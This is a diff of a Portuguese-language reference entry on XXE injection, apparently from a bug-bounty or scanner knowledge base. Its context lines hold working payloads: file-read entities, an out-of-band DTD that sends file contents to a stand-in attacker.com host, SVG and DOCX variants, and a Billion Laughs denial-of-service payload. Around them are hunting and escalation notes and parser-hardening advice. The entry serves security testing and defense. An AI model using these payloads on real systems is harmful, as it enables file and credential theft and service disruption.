@@ -10,9 +10,11 @@ vrt_id: "injection.xml_external_entity_injection"
 ---
 
 ## Summary
+
 Parsers XML que resolvem entidades externas permitem leitura de arquivos locais, SSRF, exfiltração out-of-band e, em alguns casos, RCE. Qualquer endpoint que aceite XML, SVG, DOCX/XLSX ou SOAP pode ser afetado.
 
 ## Description
+
 XML permite declarar entidades personalizadas no `DOCTYPE`. Quando o parser tem `external entities` habilitadas, uma entidade pode referenciar `file://`, `http://` ou outros esquemas, e o conteúdo é resolvido durante o parse. Isso permite:
 
 - **XXE clássico:** conteúdo do arquivo é refletido na resposta.
@@ -25,6 +27,7 @@ XML permite declarar entidades personalizadas no `DOCTYPE`. Quando o parser tem 
 Formatos alternativos que carregam XML: SVG, DOCX, XLSX, PPTX, SOAP, RSS, SAML, XHTML, configurações e uploads "XML".
 
 ## Impact
+
 - Leitura de arquivos sensíveis (`/etc/passwd`, chaves, configurações, `.env`).
 - Roubo de credenciais cloud via metadata (SSRF).
 - Exfiltração de dados internos e movimento lateral.
@@ -33,6 +36,7 @@ Formatos alternativos que carregam XML: SVG, DOCX, XLSX, PPTX, SOAP, RSS, SAML, 
 - Impacto HIGH; pode ser CRITICAL com RCE ou credenciais cloud.
 
 ## Payloads and Bypasses
+
 ```xml
 <!-- XXE clássico: leitura de arquivo -->
 <?xml version="1.0" encoding="UTF-8"?>
@@ -69,6 +73,7 @@ Formatos alternativos que carregam XML: SVG, DOCX, XLSX, PPTX, SOAP, RSS, SAML, 
 ```
 
 `evil.dtd`:
+
 ```xml
 <!ENTITY % all "<!ENTITY send SYSTEM 'http://attacker.com/?d=%file;'>">
 %all;
@@ -83,6 +88,7 @@ Formatos alternativos que carregam XML: SVG, DOCX, XLSX, PPTX, SOAP, RSS, SAML, 
 ```
 
 Variações e bypasses:
+
 ```text
 - SVG: <svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>
 - DOCX/XLSX: inserir evil.xml em word/document.xml ou [Content_Types].xml
@@ -96,6 +102,7 @@ Variações e bypasses:
 ```
 
 Billion Laughs:
+
 ```xml
 <!DOCTYPE lolz [
   <!ENTITY lol "lol">
@@ -147,11 +154,13 @@ Estes paths tambem podem ser combinados com SSRF para buscar configuracoes de ho
 | CVE-2021-29505 | XStream | 2021 | RCE via desserializacao de objeto embarcado em XML | RCE via XML |
 
 ## Target Context (Crawler Hints)
+
 - **Parâmetros comuns:** `xml`, `data`, `document`, `file`, `upload`, `content`, `body`, `payload`, `svg`, `feed`, `soap`, `saml`, `config`.
 - **Paths comuns:** `/api/import`, `/upload`, `/xml`, `/soap`, `/saml`, `/parse`, `/convert`, `/preview`, `/avatar`, `/invoice`, `/export`.
 - **Sinais:** `Content-Type: application/xml`, `text/xml`, `application/soap+xml`; upload de SVG/DOCX/XLSX; resposta contém conteúdo de arquivo; erros de parser com path local.
 
 ## Escalation Techniques
+
 XXE pode ser escalado bem alem da leitura de um unico arquivo:
 
 - **Leitura de arquivos sensiveis:** usar `file://` para extrair `/etc/shadow`, chaves SSH, `.bash_history`, arquivos de configuracao e codigo-fonte. O `.bash_history` e particularmente util por conter URLs internas, IPs e caminhos de arquivos.
@@ -166,6 +175,7 @@ XXE pode ser escalado bem alem da leitura de um unico arquivo:
 Ao avaliar impacto, considere: o parser permite SYSTEM/PUBLIC? Ha reflexao na resposta ou e blind? O servidor faz requests outbound? Quais arquivos sao acessiveis com as permissoes do processo?
 
 ## Hunting Methodology
+
 Processo passo a passo para identificar XXE:
 
 1. **Encontrar pontos de entrada XML:** mapear endpoints que recebem XML diretamente (POST body, SOAP), ou que aceitam formatos baseados em XML (SVG, DOCX, XLSX, PPTX, RSS, SAML). Buscar a string `<?xml` e blocos base64 que comecem com `LD94bWw` (que e `<?xml` em base64).
@@ -178,6 +188,7 @@ Processo passo a passo para identificar XXE:
 8. **Tentar SSRF:** substituir URL da entidade por endpoints internos e metadata cloud.
 
 ## False Positive Indicators
+
 Sinais de que a deteccao pelo scanner **nao e XXE exploravel**:
 
 - **Parser com DTD desabilitado:** muitos parsers modernos desabilitam DTDs ou entidades externas por padrao (ex: Java com `FEATURE_SECURE_PROCESSING`, .NET com `DtdProcessing.Prohibit`). A presenca de endpoint XML nao implica vulnerabilidade.
@@ -189,7 +200,9 @@ Sinais de que a deteccao pelo scanner **nao e XXE exploravel**:
 - **Formato nao-XML tratado como XML:** scanner detecta upload de SVG/DOCX mas o servidor nao processa o XML internamente (ex: armazena como blob sem parse).
 
 ## Recommendation
+
 1. Desabilitar DTDs e entidades externas no parser. Em Java:
+
 ```java
 DocumentBuilderFactory dbf = DocumentBuilderFactory.newInstance();
 dbf.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
@@ -199,15 +212,17 @@ dbf.setFeature("http://apache.org/xml/features/nonvalidating/load-external-dtd",
 dbf.setXIncludeAware(false);
 dbf.setExpandEntityReferences(false);
 ```
-2. Para StAX/SAX, desabilitar `external-general-entities`, `external-parameter-entities` e `load-external-dtd`; usar `XMLInputFactory.IS_SUPPORTING_EXTERNAL_ENTITIES = false`.
-3. Para Python, usar `defusedxml`; para .NET, `XmlReaderSettings.DtdProcessing = Prohibit` e `XmlResolver = null`.
-4. Preferir JSON quando possível; se XML for necessário, validar contra XSD e rejeitar `DOCTYPE`.
-5. Limitar tamanho de payload, profundidade e expansão de entidades; configurar timeout e memória.
-6. Em uploads, validar tipo real, desabilitar processamento de XML em SVG/DOCX e usar sandbox para conversão.
-7. Segregar o parser de XML em serviço isolado, sem acesso a filesystem/network, quando inevitável.
-8. Monitorar requisições com `DOCTYPE`, `SYSTEM`, `PUBLIC`, `file://` e chamadas OOB.
+
+1. Para StAX/SAX, desabilitar `external-general-entities`, `external-parameter-entities` e `load-external-dtd`; usar `XMLInputFactory.IS_SUPPORTING_EXTERNAL_ENTITIES = false`.
+2. Para Python, usar `defusedxml`; para .NET, `XmlReaderSettings.DtdProcessing = Prohibit` e `XmlResolver = null`.
+3. Preferir JSON quando possível; se XML for necessário, validar contra XSD e rejeitar `DOCTYPE`.
+4. Limitar tamanho de payload, profundidade e expansão de entidades; configurar timeout e memória.
+5. Em uploads, validar tipo real, desabilitar processamento de XML em SVG/DOCX e usar sandbox para conversão.
+6. Segregar o parser de XML em serviço isolado, sem acesso a filesystem/network, quando inevitável.
+7. Monitorar requisições com `DOCTYPE`, `SYSTEM`, `PUBLIC`, `file://` e chamadas OOB.
 
 ## Sources
+
 - Payload file: `xml.txt` -- 77 paths WEB-INF para enumeracao em apps Java (RichFaces, Struts, JSF, Oracle SOAP)
 - OWASP XXE Prevention Cheat Sheet
 - PortSwigger Web Security Academy -- XXE
